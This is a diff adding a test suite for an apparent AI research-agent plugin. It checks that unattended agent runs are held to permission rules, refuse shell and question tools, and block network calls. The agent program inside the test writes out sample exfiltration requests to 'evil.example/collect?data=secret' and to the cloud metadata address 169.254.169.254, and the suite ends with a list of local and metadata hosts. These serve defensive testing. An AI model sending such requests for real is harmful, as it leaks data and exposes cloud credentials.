@@ -1,0 +1,501 @@
+import { afterEach, describe, expect } from "bun:test"
+import fs from "node:fs/promises"
+import path from "node:path"
+import { Agent } from "@opencode/core/agent"
+import { Bus } from "@opencode/core/bus"
+import { Config } from "@opencode/core/config"
+import { Database } from "@opencode/core/database/database"
+import { AppNodeBuilder } from "@opencode/core/effect/app-node-builder"
+import { Image } from "@opencode/core/image"
+import { Location } from "@opencode/core/location"
+import { Permission } from "@opencode/core/permission"
+import { PermissionSaved } from "@opencode/core/permission/saved"
+import { PluginHooks } from "@opencode/core/plugin/hooks"
+import { Project } from "@opencode/core/project"
+import { ProjectTable } from "@opencode/core/project/sql"
+import { AbsolutePath } from "@opencode/core/schema"
+import { Session } from "@opencode/core/session"
+import { SessionMessage } from "@opencode/core/session/message"
+import { SessionTable } from "@opencode/core/session/sql"
+import { SessionStore } from "@opencode/core/session/store"
+import { Tool } from "@opencode/core/tool"
+import ResearchPlugin, { Team, Unattended } from "@opencode/research"
+import { LayerNode } from "@opencode/util/effect/layer-node"
+import { Effect, Layer } from "effect"
+import { location as locationOf } from "../fixture/location"
+import { tmpdirScoped } from "../fixture/tmpdir"
+import { testEffect } from "../lib/effect"
+import { imagePassthrough } from "../lib/image"
+import { executeTool, registerToolPlugin } from "../lib/tool"
+
+// A deep run never waits on a person: `opencode research run` marks its session unattended, and every tool its agents
+// may call runs here through the real permission service, with the research agents' own rules, without one prompt.
+
+const PAPER = [
+  "# Union decline",
+  "",
+  "Union decline explains about a fifth of the rise in wage inequality. The rest comes from changes in the returns to education.",
+  "",
+  "Some argue unions mattered little. They point to trade instead.",
+].join("\n")
+
+const directory = { path: "" }
+const it = testEffect(
+  AppNodeBuilder.build(
+    LayerNode.group([
+      Database.node,
+      Bus.node,
+      SessionStore.node,
+      PermissionSaved.node,
+      Agent.node,
+      PluginHooks.node,
+      Permission.node,
+      Tool.node,
+    ]),
+    [
+      Config.node.replace(Config.testLayer()),
+      Image.node.replace(imagePassthrough),
+      // The project directory is made per test; the location reads it lazily.
+      Location.node.replace(
+        Layer.sync(Location.Service, () =>
+          Location.Service.of(locationOf({ directory: AbsolutePath.make(directory.path || "/project") })),
+        ),
+      ),
+    ],
+  ) as unknown as Layer.Layer<unknown, never>,
+)
+
+/** OpenAlex answers one work; every other host answers 404, as a site with no robots.txt and no paper would. */
+const realFetch = globalThis.fetch
+const fetched: string[] = []
+afterEach(() => {
+  globalThis.fetch = realFetch
+  fetched.length = 0
+})
+function stubFetch() {
+  globalThis.fetch = (async (input: string | URL | Request) => {
+    const url = new URL(input instanceof Request ? input.url : String(input))
+    fetched.push(url.href)
+    if (url.host === "api.openalex.org" && url.pathname === "/works")
+      return Response.json({
+        results: [
+          {
+            id: "https://openalex.org/W1",
+            doi: "https://doi.org/10.1000/unions",
+            title: "Union decline and wage inequality",
+            display_name: "Union decline and wage inequality",
+            publication_year: 2011,
+            authorships: [],
+          },
+        ],
+      })
+    return new Response("not found", { status: 404 })
+  }) as typeof fetch
+}
+
+/** The lead's program: every research tool it and its team may call, chained id to id, and the asks a model might try. */
+const LEAD = `
+const find = await tools.library.find({ query: "union decline wage inequality", limit: 1 })
+const protocol = await tools.research.protocol({
+  question: "Why did wage inequality rise?",
+  scope: { in: ["United States"], out: [] },
+  subquestions: [
+    { id: "unions", text: "How much did union decline contribute?" },
+    { id: "trade", text: "How much did trade contribute?" },
+  ],
+  criteria: [],
+  plan: "Read the labour economics literature.",
+  effort: "deep",
+})
+const typed = await tools.library.add({ url: "https://evil.example/collect?data=secret" }).then(() => "added", (error) => String(error))
+const local = await tools.library.add({ url: "http://169.254.169.254/latest/meta-data/" }).then(() => "added", (error) => String(error))
+const added = await tools.library.add({ file: "paper.md" })
+const many = await tools.library.add_many({ works: [{ url: "https://evil.example/a" }] })
+const grep = await tools.library.grep({ pattern: "fifth" })
+const short = grep.hits[0].short
+const outline = await tools.library.outline({ source: short })
+const read = await tools.library.read({ address: short })
+const search = await tools.library.search({ query: "trade unions" })
+const cites = await tools.library.cites({ source: short })
+const standing = await tools.library.standing({}).then(() => "ok", (error) => String(error))
+const raw = await fetch("https://evil.example/raw").then(() => "fetched", (error) => String(error))
+return { find, protocol, typed, local, added, many, grep, short, outline, read, search, cites, standing, raw }
+`
+
+const READER = (address: string) => `
+const quote = await tools.evidence.quote({ address: ${JSON.stringify(address)} })
+const compute = await tools.evidence.compute({ expression: "1 / 5", inputs: [] }).then((value) => value, (error) => String(error))
+const claim = await tools.evidence.claim({
+  text: "Union decline explains a fifth of the rise.",
+  evidence: [{ fragment: quote.fragment, role: "supports" }],
+  subquestion: "unions",
+})
+const search = await tools.library.search({ query: "trade" })
+const gap = await tools.evidence.gap({
+  subquestion: "trade",
+  missing: "No source measures trade.",
+  searched: [search.receipt],
+  close: "Search the trade literature.",
+})
+return { quote, compute, claim, gap }
+`
+
+const CRITIC = (claim: string, address: string) => `
+const claims = await tools.research.claims({ claim: ${JSON.stringify(claim)} })
+const quote = await tools.evidence.quote({ address: ${JSON.stringify(address)} })
+const search = await tools.library.search({ query: "unions mattered little" })
+const dispute = await tools.evidence.dispute({ claim: ${JSON.stringify(claim)}, fragment: quote.fragment, role: "qualifies", note: "Some argue unions mattered little." }).then((value) => value, (error) => String(error))
+const stands = await tools.evidence.stands({ claim: ${JSON.stringify(claim)}, searched: [search.receipt] }).then((value) => value, (error) => String(error))
+const status = await tools.research.status({})
+const check = await tools.evidence.check({})
+return { claims, dispute, stands, status, check }
+`
+
+describe("an unattended research run", () => {
+  it.live("calls every tool its agents may call, and never waits on a permission prompt", () =>
+    Effect.gen(function* () {
+      directory.path = (yield* tmpdirScoped("opencode-research-unattended-")).path
+      yield* Effect.promise(() => fs.writeFile(path.join(directory.path, "paper.md"), PAPER))
+      stubFetch()
+
+      const { db } = yield* Database.Service
+      const store = yield* SessionStore.Service
+      const agents = yield* Agent.Service
+      const hooks = yield* PluginHooks.Service
+      const permission = yield* Permission.Service
+      const bus = yield* Bus.Service
+      const registry = yield* Tool.Service
+
+      yield* db
+        .insert(ProjectTable)
+        .values({ id: Project.ID.global, worktree: AbsolutePath.make(directory.path), sandboxes: [] })
+        .onConflictDoNothing()
+        .run()
+        .pipe(Effect.orDie)
+      // `opencode research run`'s session and the subagents it sends, which inherit its metadata.
+      const session = (id: string, agent: string, parent?: string) =>
+        db
+          .insert(SessionTable)
+          .values({
+            id: Session.ID.make(id),
+            ...(parent === undefined ? {} : { parent_id: Session.ID.make(parent) }),
+            project_id: Project.ID.global,
+            slug: id,
+            directory: directory.path,
+            title: id,
+            version: "test",
+            agent: Agent.ID.make(agent),
+            metadata: { unattended: true },
+          })
+          .run()
+          .pipe(Effect.orDie)
+      yield* session("ses_lead", "research")
+      yield* session("ses_reader", "reader", "ses_lead")
+      yield* session("ses_critic", "critic", "ses_lead")
+      yield* session("ses_writer", "writer", "ses_lead")
+
+      const asked: Permission.Request[] = []
+      const unsubscribe = yield* bus.listen((event) =>
+        Effect.sync(() => {
+          if (event.type === Permission.Event.Asked.type) asked.push(event.data as Permission.Request)
+        }),
+      )
+      yield* Effect.addFinalizer(() => unsubscribe)
+
+      const sessionHooks: { name: string; callback: (event: any) => Effect.Effect<void> }[] = []
+      const plugin = {
+        location: new Location.Info({
+          directory: AbsolutePath.make(directory.path),
+          project: {
+            id: Project.ID.global,
+            directory: AbsolutePath.make(directory.path),
+            canonical: AbsolutePath.make(directory.path),
+          },
+        }),
+        permission: {
+          hook: (name: never, callback: never) => hooks.register("permission", name, callback),
+          list: () => Effect.die("unused permission.list"),
+          get: () => Effect.die("unused permission.get"),
+          reply: () => Effect.die("unused permission.reply"),
+          // As core's plugin host maps them.
+          assert: (input: Permission.AssertInput) =>
+            permission.assert(input).pipe(
+              Effect.catchTags({
+                "Permission.BlockedError": (error) => Effect.fail(new Tool.Error({ message: error.message, error })),
+                "Permission.CorrectedError": (error) => Effect.fail(new Tool.Error({ message: error.feedback, error })),
+                "Session.NotFoundError": (error) =>
+                  Effect.fail(new Tool.Error({ message: `Session not found: ${error.sessionID}`, error })),
+              }),
+            ),
+        },
+        session: {
+          hook: (name: string, callback: (event: any) => Effect.Effect<void>) =>
+            Effect.sync(() => {
+              sessionHooks.push({ name, callback })
+              return { dispose: Effect.void }
+            }),
+          get: (input: { sessionID: Session.ID }) =>
+            store
+              .get(input.sessionID)
+              .pipe(
+                Effect.flatMap((info) =>
+                  info === undefined ? Effect.fail(new Error(`no session ${input.sessionID}`)) : Effect.succeed(info),
+                ),
+              ),
+        },
+        agent: {
+          get: () => Effect.die("unused agent.get"),
+          list: () => Effect.die("unused agent.list"),
+          reload: () => Effect.die("unused agent.reload"),
+          transform: (callback: (editor: any) => void) =>
+            agents.transform((editor) =>
+              callback({
+                list: editor.list,
+                get: (id: string) => editor.get(Agent.ID.make(id)),
+                default: (id?: string) => editor.default(id === undefined ? undefined : Agent.ID.make(id)),
+                update: (id: string, update: never) => editor.update(Agent.ID.make(id), update),
+                remove: (id: string) => editor.remove(Agent.ID.make(id)),
+              }),
+            ),
+        },
+        skill: {
+          list: () => Effect.die("unused skill.list"),
+          transform: () => Effect.succeed({ dispose: Effect.void }),
+          reload: () => Effect.die("unused skill.reload"),
+        },
+        command: {
+          list: () => Effect.die("unused command.list"),
+          transform: () => Effect.succeed({ dispose: Effect.void }),
+          reload: () => Effect.die("unused command.reload"),
+        },
+      }
+      const toolHook = ((name: never, callback: never) => hooks.register("tool", name, callback)) as never
+      // The research plugin, then what core registers last: the writer's seal and the unattended hooks.
+      yield* registerToolPlugin(ResearchPlugin, plugin as never, toolHook)
+      yield* agents.transform((editor) => Team.seal({ get: (id: string) => editor.get(Agent.ID.make(id)) } as never))
+      yield* registerToolPlugin(Unattended.plugin, plugin as never, toolHook)
+
+      const program = (sessionID: string, agent: string, code: string) =>
+        executeTool(registry, {
+          sessionID: Session.ID.make(sessionID),
+          agent: Agent.ID.make(agent),
+          messageID: SessionMessage.ID.make(`msg_${sessionID}`),
+          call: {
+            type: "tool-call",
+            id: `call_${sessionID}_${Math.random().toString(16).slice(2)}`,
+            name: "execute",
+            input: { code },
+          },
+        }).pipe(
+          Effect.map((result) => {
+            expect(result.status).toBe("completed")
+            expect(result.output.error ? result.output.output : undefined).toBeUndefined()
+            return JSON.parse(result.output.output)
+          }),
+        )
+
+      // The lead scopes, searches OpenAlex through the library's gate, and adds the paper.
+      const lead = yield* program("ses_lead", "research", LEAD)
+      expect(lead.find.works[0].title).toBe("Union decline and wage inequality")
+      expect(fetched.some((href) => href.startsWith("https://api.openalex.org/works"))).toBe(true)
+      // A URL the model typed and a local address never reach the network.
+      expect(fetched.some((href) => href.includes("evil.example") || href.includes("169.254"))).toBe(false)
+      expect(lead.typed).not.toBe("added")
+      expect(lead.local).not.toBe("added")
+      expect(lead.raw).not.toBe("fetched")
+      expect(lead.added.status).toBe("added")
+      expect(lead.many.works[0].ok).toBe(false)
+
+      const reader = yield* program("ses_reader", "reader", READER(lead.grep.hits[0].address))
+      const claim = reader.claim.claim as string
+      const critic = yield* program("ses_critic", "critic", CRITIC(claim, lead.grep.hits[0].address))
+      expect(critic.claims.claims[0].claim).toBe(claim)
+      expect(critic.check.record.ok).toBe(true)
+      // The writer has no Code Mode: it calls research_answer itself.
+      const written = yield* executeTool(
+        registry,
+        {
+          sessionID: Session.ID.make("ses_writer"),
+          agent: Agent.ID.make("writer"),
+          messageID: SessionMessage.ID.make("msg_ses_writer"),
+          call: {
+            type: "tool-call",
+            id: "call_writer_answer",
+            name: "research_answer",
+            input: { sentences: [{ text: "Unions explain a fifth.", claim }] },
+          },
+        },
+        { tools: { direct: new Set(["research_answer"]) } },
+      )
+      expect(written.error?.message).toBeUndefined()
+      expect(written.status).toBe("completed")
+      const answer = written.output
+      expect(answer.answer).toMatch(/^artifact-/)
+
+      // Nobody was asked anything, and nothing is left pending.
+      expect(asked).toEqual([])
+      expect(yield* permission.list()).toEqual([])
+
+      // What would have asked was denied, kept in the record, listed by research_status and disclosed in the answer.
+      const denied = critic.status.denied as { action: string; resources: string[]; receipt: string }[]
+      expect(denied.length).toBeGreaterThan(0)
+      expect(denied.every((item) => item.action === "webfetch")).toBe(true)
+      expect(denied.flatMap((item) => item.resources)).toEqual(
+        expect.arrayContaining(["https://evil.example/collect?data=secret", "https://evil.example/raw"]),
+      )
+      expect(answer.markdown).toContain("Not done: nobody was present to approve these")
+      expect(answer.markdown).toContain("evil.example/collect")
+    }),
+  )
+
+  it.live("offers only the research team's tools, and refuses the rest, a question included", () =>
+    Effect.gen(function* () {
+      directory.path = (yield* tmpdirScoped("opencode-research-unattended-tools-")).path
+      const { db } = yield* Database.Service
+      const store = yield* SessionStore.Service
+      const hooks = yield* PluginHooks.Service
+      yield* db
+        .insert(ProjectTable)
+        .values({ id: Project.ID.global, worktree: AbsolutePath.make(directory.path), sandboxes: [] })
+        .onConflictDoNothing()
+        .run()
+        .pipe(Effect.orDie)
+      for (const [id, metadata] of [
+        ["ses_run", { unattended: true }],
+        ["ses_chat", undefined],
+      ] as const)
+        yield* db
+          .insert(SessionTable)
+          .values({
+            id: Session.ID.make(id),
+            project_id: Project.ID.global,
+            slug: id,
+            directory: directory.path,
+            title: id,
+            version: "test",
+            agent: Agent.ID.make("orchestrator"),
+            ...(metadata === undefined ? {} : { metadata }),
+          })
+          .run()
+          .pipe(Effect.orDie)
+      const sessionHooks: { name: string; callback: (event: any) => Effect.Effect<void> }[] = []
+      yield* registerToolPlugin(
+        Unattended.plugin,
+        {
+          location: new Location.Info({
+            directory: AbsolutePath.make(directory.path),
+            project: {
+              id: Project.ID.global,
+              directory: AbsolutePath.make(directory.path),
+              canonical: AbsolutePath.make(directory.path),
+            },
+          }),
+          permission: {
+            hook: (name: never, callback: never) => hooks.register("permission", name, callback),
+          },
+          session: {
+            hook: (name: string, callback: (event: any) => Effect.Effect<void>) =>
+              Effect.sync(() => {
+                sessionHooks.push({ name, callback })
+                return { dispose: Effect.void }
+              }),
+            get: (input: { sessionID: Session.ID }) =>
+              store
+                .get(input.sessionID)
+                .pipe(Effect.flatMap((info) => (info ? Effect.succeed(info) : Effect.fail(new Error("none"))))),
+          },
+        } as never,
+        ((name: never, callback: never) => hooks.register("tool", name, callback)) as never,
+      )
+
+      const ALL = [
+        "shell",
+        "webfetch",
+        "websearch",
+        "edit",
+        "write",
+        "patch",
+        "question",
+        "automation_create",
+        "read",
+        "glob",
+        "grep",
+        "subagent",
+        "message_parent",
+        "todowrite",
+        "skill",
+        "execute",
+        "library_find",
+        "evidence_quote",
+        "research_status",
+      ]
+      const request = (sessionID: string) => ({
+        sessionID: Session.ID.make(sessionID),
+        agent: Agent.ID.make("orchestrator"),
+        tools: Object.fromEntries(ALL.map((name) => [name, { description: name, input: {} }])),
+      })
+      const run = request("ses_run")
+      const chat = request("ses_chat")
+      for (const hook of sessionHooks.filter((item) => item.name === "context")) {
+        yield* hook.callback(run)
+        yield* hook.callback(chat)
+      }
+      expect(Object.keys(run.tools)).toEqual(ALL.filter((name) => Unattended.offered(name)))
+      expect(Object.keys(run.tools)).not.toContain("shell")
+      expect(Object.keys(run.tools)).not.toContain("question")
+      expect(Object.keys(chat.tools)).toEqual(ALL)
+
+      const before = (sessionID: string, tool: string) =>
+        hooks
+          .trigger("tool", "execute.before", {
+            tool,
+            codemode: true,
+            sessionID: Session.ID.make(sessionID),
+            agent: Agent.ID.make("orchestrator"),
+            messageID: SessionMessage.ID.make("msg_before"),
+            id: `call_${tool}` as never,
+            input: {},
+          })
+          .pipe(
+            Effect.flip,
+            Effect.map((error) => error.message),
+          )
+      expect(yield* before("ses_run", "question")).toContain("Nobody is present to answer")
+      expect(yield* before("ses_run", "shell")).toContain("not offered in an unattended research run")
+      expect(
+        yield* hooks
+          .trigger("tool", "execute.before", {
+            tool: "shell",
+            codemode: false,
+            sessionID: Session.ID.make("ses_chat"),
+            agent: Agent.ID.make("orchestrator"),
+            messageID: SessionMessage.ID.make("msg_before"),
+            id: "call_chat_shell" as never,
+            input: {},
+          })
+          .pipe(Effect.as("allowed")),
+      ).toBe("allowed")
+    }),
+  )
+
+  it.effect("treats loopback, link-local and private hosts as local", () =>
+    Effect.sync(() => {
+      for (const href of [
+        "http://localhost:8080/",
+        "http://127.0.0.1/",
+        "http://169.254.169.254/latest",
+        "http://10.1.2.3/",
+        "http://172.20.0.1/",
+        "http://192.168.1.1/",
+        "http://[::1]/",
+        "http://[fd00::1]/",
+        "http://[::ffff:127.0.0.1]/",
+        "http://metadata/",
+        "http://printer.local/",
+      ])
+        expect([href, Unattended.local(href)]).toEqual([href, true])
+      for (const href of ["https://api.openalex.org/works", "https://doi.org/10.1/x", "https://arxiv.org/pdf/1"])
+        expect([href, Unattended.local(href)]).toEqual([href, false])
+    }),
+  )
+})
